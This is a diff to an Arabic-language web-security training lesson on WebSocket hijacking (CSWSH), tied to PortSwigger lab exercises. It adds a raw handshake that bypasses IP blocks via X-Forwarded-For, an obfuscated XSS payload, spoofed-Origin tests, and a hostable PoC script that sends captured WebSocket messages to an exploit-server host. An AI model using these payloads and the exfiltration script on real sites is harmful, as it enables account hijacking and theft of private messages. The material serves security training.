@@ -82,10 +82,46 @@ sequenceDiagram
 - تحقق من ثلاث نقاط في المصافحة: هل هي `wss://`؟ هل ترفض `Origin` خارجي غير مطابق؟ وهل تعتمد على كوكي `SameSite=None` أم تذكرة/رأس مصادقة؟
 - تحقق بين حسابين تجريبيين مملوكين لك من عدم إمكانية الاشتراك في قناة الحساب الآخر بتغيير `room_id` في رسالة `JSON`.
 
-## خطوات التطبيق العملية
+## خطوات التطبيق العملية والطلبات الخام (`LAB-012` — `PortSwigger`)
 
-1. أكمل الدروس التمهيدية لقسم `WebSockets` في `PortSwigger Academy` (`LAB-012`).
-2. راجع في الكود المصدري لأي مشروع تدريبي معالج `ws.on("connection")` وتحقق من وجود فحص `origin` وفحص `AuthZ` داخل `ws.on("message")`.
+1. **مثال مصافحة الترقية خامًا في `Burp Repeater` (تخطي فلتر `IP` عبر `X-Forwarded-For`):**
+
+```http
+GET /chat HTTP/1.1
+Host: lab.web-security-academy.net
+Origin: https://lab.web-security-academy.net
+Connection: Upgrade
+Upgrade: websocket
+Sec-WebSocket-Version: 13
+Sec-WebSocket-Key: dGhlIHNhbXBsZSBub25jZQ==
+X-Forwarded-For: 1.2.3.4
+Cookie: session=LAB_SESSION
+```
+
+*(عند حظر حسابك أو `IP` في مختبر `Manipulating the WebSocket handshake to exploit vulnerabilities`، أعد الاتصال بتغيير قيمة `X-Forwarded-For` ثم أرسل رسالة `XSS` مرمّزة بـ HTML entities أو تغليف غير تقليدي مثل `<img src=1 oNeRrOr=alert(1)>` داخل `JSON`).*
+
+2. **هيكل صفحة `CSWSH PoC` جاهز للاستضافة على `Exploit Server` في مختبر `PortSwigger`:**
+
+```html
+<script>
+  var ws = new WebSocket("wss://LAB_HOST.web-security-academy.net/chat");
+  ws.onopen = function () {
+    ws.send("READY");
+  };
+  ws.onmessage = function (event) {
+    fetch("https://EXPLOIT_SERVER.exploit-server.net/?msg=" + encodeURIComponent(event.data));
+  };
+</script>
+```
+
+3. **سير عمل الفحص داخل `Burp Suite`:**
+   - افتح **`Proxy → WebSockets history`** وارصد كل قناة مفتوحة (`wss://`)، ثم انقل أي رسالة `{"message":"..."}` إلى **`Repeater`** (`Right click → Send to Repeater`) لاختبار: (أ) تبديل `room_id`/`ticket_id`/`user_id` بين حسابيك التجريبيين (`BOLA`)، (ب) حقن `SQLi`/`XSS` داخل قيم `JSON` لأن الـ `WAF` غالبًا لا يفحص إطارات `WebSocket` كما يفحص `HTTP`!، (ج) إرسال `Origin: https://evil.invalid` ثم `Origin: https://target.com.evil.invalid` ثم حذف `Origin` تمامًا في المصافحة، (د) إبطال الجلسة (`Logout`) ومحاولة إعادة إرسال رسالة عبر الاتصال القديم المفتوح.
+4. **تقارير `HackerOne` حقيقية لدراسة النمط:** [Superhuman / Grammarly #535436](https://hackerone.com/reports/535436) (`CSWSH` → قراءة/استغلال بيانات عبر `WebSocket`) · [Nuri #862835](https://hackerone.com/reports/862835) (خلل تحقق `WebSocket`). لاحظ أهمية إثبات **استلام بيانات خاصة أو تنفيذ فعل باسم الضحية** مع وجود كوكي `SameSite=None` (لأن `SameSite=Lax/Strict` الحديثة في `Chrome` تمنع كثيرًا من `CSWSH` إلا في سياق فرعي `Same-Site`!).
+5. **قائمة الصيّاد السريعة (`60-Second Checklist`) وسلسلة التصعيد:**
+   - **قراءة الرأس:** هل المصافحة تتحقق من `Origin` بدقة حرفية أم `includes()` أم تتجاهل `Origin: null`؟
+   - **كوكي مقابل تذكرة:** إذا أضفت معلمة `?token=...` لمصافحة `WS` فراجع هل تبقى صالحة بعد إعادة التحميل وهل تتسرّب عبر سجلات الخادم/البروكسي.
+   - **التصعيد الواقعي:** كثير من `Stored XSS` عبر غرف الدردشة أو إشعارات `WebSocket` يتجاوز `WAF` كليًا لأنه يُرسَل داخل إطار `JSON` عبر `wss://`، فإذا كانت القناة عامة أو مشتركة مع مشرف دعم فني يتحول الخلل إلى **`Blind XSS` / سرقة صلاحية إدارية**! كما راجع هل يعيد الخادم بث رسائل مستخدم آخر بمجرد تغيير `channel` أو `tenant_id` في أول رسالة اشتراك.
+   - **ربط بـ `GraphQL Subscriptions` و`AI Streaming`:** تستخدم واجهات **`AI Chat` الحية** و**`GraphQL Subscriptions`** (`LSN-054`) نفس آلية `wss://`؛ اختبر دائمًا **إغلاق القناة بعد `Logout`**، و**`Origin` غير مطابق**، و**إرسال حقل غير متوقع (`role`/`conversation_id`)** بين حسابيك التجريبيين (`user_a`/`user_b`)!
 
 ## المختبر ورابطه وطريقة تشغيله
 
@@ -116,4 +152,4 @@ sequenceDiagram
 
 ## شرط الإتقان القابل للقياس
 
-تُعد متقنًا لهذا الدرس إذا استطعت: (1) شرح `CSWSH` وشروط وقوعها، (2) تحديد 3 ثغرات تقع داخل حمولات رسائل `WebSocket` لا في المصافحة، (3) تصميم قائمة تشديد من 5 بنود متوافقة مع `SRC-0053`، و(4) تحقيق `>= 4/5` في [self-check.md](self-check.md).
+تُعد متقنًا لهذا الدرس (`Hunting-First`) إذا استطعت: (1) حلّ مختبري **`CSWSH`** و**`Manipulating WebSocket messages`** في [LAB-012](../../../02_labs/remote/LAB-012/brief.md) (`Solved`) مع حفظ مصافحة الترقية ورسالة `JSON` الخام وكود الـ `PoC`، (2) فحص `Origin` و`BOLA` لكل رسالة و`Logout` persistence، (3) كتابة تقرير موجز يوضح أثر `SameSite` الفعلي *(قائمة التشديد من `SRC-0053` إضافة اختيارية +1)*، و(4) تحقيق `>= 4/5` في [self-check.md](self-check.md).
